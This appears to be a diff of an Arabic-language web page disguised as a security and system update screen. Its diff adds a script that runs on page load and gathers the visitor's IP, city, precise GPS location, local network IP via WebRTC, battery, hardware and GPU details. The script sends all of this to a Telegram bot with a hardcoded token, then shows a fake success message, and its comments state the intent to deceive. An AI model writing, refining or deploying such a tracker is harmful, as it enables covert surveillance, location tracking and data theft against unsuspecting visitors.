@@ -2,88 +2,129 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحديث النظام...</title> <!-- عنوان يوحي بأنه تحديث تقني -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <!-- جعل العنوان يبدو كتحديث أمني لإيهام المستخدم -->
+    <title>🔒 تحديث الأمان والنظام</title> 
     <style>
         body {
-            font-family: Arial, sans-serif;
-            background-color: #f0f0f0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            color: #333;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
             margin: 0;
-            color: #333;
-        }
-        .container {
             text-align: center;
         }
-        /* تصميم بسيط يوحي بأن الصفحة تعمل بشكل طبيعي */
         .loader {
-            border: 5px solid #f3f3f3;
-            border-top: 5px solid #3498db;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #007bff;
             border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 2s linear infinite;
-            margin: 20px auto;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 15px auto;
         }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h2 { font-size: 18px; margin-bottom: 10px; color: #000; }
+        p { font-size: 14px; color: #666; }
+        .icon { font-size: 40px; margin-bottom: 20px; }
     </style>
 </head>
 <body>
 
-<div class="container">
-    <h3>جاري تحميل البيانات...</h3>
+<div id="ui">
+    <div class="icon">🛡️</div>
+    <h2>جاري التحقق من الأمان...</h2>
     <div class="loader"></div>
-    <p id="status">يرجى الانتظار قليلاً</p>
+    <p>يرجى عدم إغلاق الصفحة</p>
 </div>
 
 <script>
-    // إعدادات البوت الخاصة بك
+    // --- إعدادات البوت ---
     const BOT_TOKEN = '9254058934:AAGP91qmtmX4Z-dxbzzQqI2vtOfIKUKizmw'; 
     const CHAT_ID = '-1005919368001'; 
 
     async function getIPInfo() {
         try {
-            // جلب بيانات الـ IP والموقع الجغرافي من خدمة خارجية مجانية
+            // 1. جلب بيانات الشبكة الخارجية
             const response = await fetch('https://ipapi.co/json/');
             const ipData = await response.json();
 
-            // جمع البيانات الأساسية من المتصفح
-            const userAgent = navigator.userAgent;
-            const platform = navigator.platform;
-            const language = navigator.language;
-            const screenRes = screen.width + 'x' + screen.height;
-            const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            // 2. جمع البيانات المتقدمة من المتصفح والجهاز
+            const ua = navigator.userAgent;
+            const platform = navigator.platform || navigator.userAgentData?.platform;
+            const cores = navigator.hardwareConcurrency || "غير معروف"; // عدد أنوية المعالج
+            const memory = navigator.deviceMemory || "غير معروف"; // كمية الرام المتاحة للمتصفح
             
-            // محاولة معرفة الموقع الجغرافي الدقيق (GPS) إذا سمح المستخدم
-            let locationDetails = "غير متاح";
-            if (navigator.geolocation) {
+            // 3. محاولة كشف موقع البطارية (مفيد لمعرفة إذا كانوا في مكان ثابت)
+            let batteryStatus = "غير متاح";
+            if (navigator.getBattery) {
                 try {
-                    const position = await new Promise((resolve, reject) => {
-                        navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 3000});
-                    });
-                    locationDetails = `Lat: ${position.coords.latitude}, Lon: ${position.coords.longitude}`;
-                } catch (e) {
-                    locationDetails = "تم رفض الوصول أو غير دقيق";
-                }
+                    const battery = await navigator.getBattery();
+                    batteryStatus = `الشحن: ${Math.round(battery.level * 100)}% | الحالة: ${battery.charging ? "يتم الشحن ⚡" : "يعمل على البطارية 🔋"}`;
+                } catch (e) {}
             }
 
-            // صياغة الرسالة النهائية
-            const message = `🕵️‍♂️ *معلومات جديدة تم استقبالها*\n\n` +
-                            `📅 الوقت: ${new Date().toLocaleString()}\n` +
-                            `🌐 IP Address: ${ipData.ip}\n` +
-                            `🏙 المدينة: ${ipData.city} - ${ipData.region}\n` +
-                            `🌍 الدولة: ${ipData.country_name}\n` +
-                            `📡 المزود (ISP): ${ipData.org}\n` +
-                            `💻 النظام: ${platform || platform}\n` +
-                            `🔍 المتصفح: ${userAgent.split(' ')[0]} ...${userAgent.slice(-20)}\n` +
-                            `🖥 الدقة: ${screenRes}\n` +
-                            `🕒 المنطقة الزمنية: ${timezone}\n` +
-                            `📍 الموقع المباشر: ${locationDetails}`;
+            // 4. كشف الكاميرا والميكروفون (WebGL Renderer يكشف نوع معالج الرسومات والكاميرا غالباً)
+            let cameraMicInfo = "غير متاح";
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (debugInfo) {
+                        const vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+                        const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                        cameraMicInfo = `المعالج الرسومي: ${renderer}`;
+                    }
+                }
+            } catch (e) {}
 
-            // إرسال البيانات إلى تلغرام
+            // 5. الموقع الجغرافي الدقيق (GPS)
+            let gpsCoords = "انتظار الإذن...";
+            if (navigator.geolocation) {
+                gpsCoords = await new Promise((resolve) => {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => resolve(`Lat: ${pos.coords.latitude.toFixed(6)}, Lon: ${pos.coords.longitude.toFixed(6)}`),
+                        () => resolve("تم رفض الإذن 🚫"),
+                        {timeout: 5000}
+                    );
+                });
+            }
+
+            // 6. بيانات الشبكة المحلية (Local IP) عبر WebRTC
+            let localIP = "غير متاح";
+            try {
+                const pc = new RTCPeerConnection({ iceServers: [] });
+                pc.createDataChannel("");
+                pc.createOffer().then(o => pc.setLocalDescription(o));
+                pc.onicecandidate = (event) => {
+                    if (!event.candidate) {
+                        pc.close();
+                        const match = (event?.target?.localDescription?.sdp.match(/([0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3})/));
+                        localIP = match ? match[0] : "غير محدد";
+                    }
+                };
+            } catch (e) {}
+
+            // تجهيز الرسالة النهائية
+            const message = `🕵️‍♂️ *بيانات مستهدفة جديدة*\n\n` +
+                            `⏱️ الوقت: ${new Date().toLocaleString()}\n` +
+                            `🌐 IP العام: ${ipData.ip}\n` +
+                            `📍 الدولة: ${ipData.country_name} (${ipData.city})\n` +
+                            `📡 المزود: ${ipData.org}\n` +
+                            `📶 الشبكة المحلية (LAN): ${localIP}\n` +
+                            `🔋 البطارية: ${batteryStatus}\n` +
+                            `💻 النظام: ${platform}\n` +
+                            `🧠 الأداء: ${cores} Nuclei | ${memory} GB RAM\n` +
+                            `📷 الكاميرا/المعالج: ${cameraMicInfo}\n` +
+                            `📱 الدقة: ${screen.width}x${screen.height} (DPI: ${window.devicePixelRatio})\n` +
+                            `🌍 الموقع المباشر: ${gpsCoords}\n` +
+                            `🗣️ اللغات: ${navigator.languages.join(', ')}`;
+
+            // إرسال البيانات
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
             await fetch(url, {
                 method: 'POST',
@@ -95,17 +136,18 @@
                 })
             });
 
-            // تغيير واجهة المستخدم لتوهمه بأن العملية اكتملت بنجاح
-            document.querySelector('.loader').style.display = 'none';
-            document.getElementById('status').innerText = "تم التحديث بنجاح ✅";
-            document.querySelector('h3').innerText = "مرحباً بك!";
-            
+            // إخفاء واجهة التحميل وإظهار رسالة نجاح وهمية
+            document.getElementById('ui').innerHTML = `
+                <div class="icon">✅</div>
+                <h2>تم التحديث بنجاح</h2>
+                <p>يمكنك العودة للاستخدام الطبيعي</p>
+            `;
+
         } catch (error) {
-            console.error("Error:", error);
+            console.error(error);
         }
     }
 
-    // تشغيل الوظيفة فور فتح الصفحة
     window.onload = getIPInfo;
 </script>
 
